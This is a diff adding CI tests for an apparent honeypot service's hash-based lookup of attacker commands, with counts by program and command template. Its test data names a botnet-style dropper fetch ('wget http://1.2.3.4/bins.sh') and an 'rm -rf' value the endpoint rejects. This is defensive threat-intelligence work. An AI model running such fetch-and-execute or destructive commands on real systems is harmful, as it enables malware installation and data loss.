@@ -582,6 +582,34 @@ jobs:
           assert "rejects a 2-char prefix" "400" "$(status "$PUB/passwords/range/8d")"
           assert "rejects a non-hex prefix" "400" "$(status "$PUB/passwords/range/zzz")"
 
+          echo "--- command lookup by hash (the Try it page) ---"
+          sha() { printf '%s' "$1" | sha256sum | cut -d' ' -f1; }
+          lookup="$PUB/commands/lookup"
+          assert "finds a command by its hash alone" "5" \
+            "$(jq_get "$lookup?sha256=$(sha 'wget http://1.2.3.4/bins.sh')" '.exact.total')"
+          assert "with the addresses it came from" "2" \
+            "$(jq_get "$lookup?sha256=$(sha 'wget http://1.2.3.4/bins.sh')" '.exact.unique_ips')"
+          assert "an unseen command is null, not an error" "null" \
+            "$(jq_get "$lookup?sha256=$(sha 'never typed')" '.exact')"
+          # The log artifact has the largest count in the table and is not
+          # something anybody ran.
+          assert "a log artifact is not a command" "null" \
+            "$(jq_get "$lookup?sha256=$(sha 'Remote SSH version: SSH-2.0-Go')" '.exact')"
+          # 5 + 4 as wget, 2 more through busybox.
+          assert "adds up every attempt that used a program" "11" \
+            "$(jq_get "$lookup?sha256=$(sha 'never typed')&program=wget" '.program.total')"
+          assert "a program nobody ran is zero" "0" \
+            "$(jq_get "$lookup?sha256=$(sha 'never typed')&program=constructor" '.program.total')"
+          # The page promises the text of a command is not sent. Refusing
+          # anything but a hash is what holds it to that.
+          assert "rejects the command itself" "400" "$(status "$lookup?sha256=uname+-a")"
+          assert "rejects a missing hash" "400" "$(status "$lookup")"
+          assert "rejects a repeated hash" "400" "$(status "$lookup?sha256=$(sha a)&sha256=$(sha b)")"
+          assert "rejects a program with a space in it" "400" \
+            "$(status "$lookup?sha256=$(sha a)&program=rm+-rf")"
+          assert "the technique catalogue carries its patterns" "true" \
+            "$(jq_get "$PUB/mitre" 'all(.[]; (.patterns | length) > 0 and all(.patterns[]; .source != ""))')"
+
           echo "--- featured session (front-page replay) ---"
           # s001 runs 4 commands; s002 runs 1; s003 runs 1. The busiest must win,
           # not the most recent — picking by recency is what makes the normal
@@ -661,6 +689,8 @@ jobs:
           # Two raw rows, one template: the collapse this phase exists for.
           assert "two randomised drops share one template" "2|1" \
             "$("${PSQL[@]}" -qtA -c "SELECT count(*) || '|' || count(DISTINCT command_template) FROM cowrie_unique_commands WHERE command LIKE 'scp -t /tmp/%'")"
+          assert "and the lookup adds up the whole family" "2|2" \
+            "$(jq_get "$lookup?sha256=$(sha 'never typed')&template=$(sha 'scp -t /tmp/<RAND8>')" '.template | "\(.total)|\(.commands)"')"
           # The raw text is the thing Phase 4 extracts indicators from. If a
           # template ever overwrote it, every C2 address and wallet in the
           # history would be gone and nothing would error.
